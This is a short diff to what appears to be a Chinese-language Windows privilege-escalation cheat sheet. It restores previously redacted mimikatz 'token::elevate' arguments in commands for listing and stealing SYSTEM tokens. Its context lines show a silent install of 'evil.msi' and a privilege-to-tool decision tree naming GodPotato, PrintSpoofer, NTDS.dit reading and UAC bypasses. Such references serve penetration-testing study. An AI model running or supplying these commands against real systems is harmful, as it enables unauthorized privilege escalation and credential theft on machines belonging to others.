@@ -192,10 +192,10 @@ msiexec /quiet /qn /i evil.msi
 
 ```powershell
 # 列出进程和 token
-.\mimikatz.exe "privilege::debug" "token:<REDACTED>" "token::list" "exit"
+.\mimikatz.exe "privilege::debug" "token::elevate" "token::list" "exit"
 
 # 窃取 SYSTEM token
-.\mimikatz.exe "privilege::debug" "token:<REDACTED>" "exit"
+.\mimikatz.exe "privilege::debug" "token::elevate" "exit"
 # 现在以 SYSTEM 运行
 
 # Incognito（Metasploit 模块）
@@ -315,7 +315,7 @@ Add-Type $p
 ```
 whoami /priv
  ├─ SeImpersonatePrivilege → GodPotato（首选）/ PrintSpoofer
- ├─ SeDebugPrivilege → mimikatz token:<REDACTED>
+ ├─ SeDebugPrivilege → mimikatz token::elevate
  ├─ SeBackupPrivilege → 读取任意文件（NTDS.dit）
  └─ 无特权 →
  ├─ UAC 开启 → fodhelper / UACME
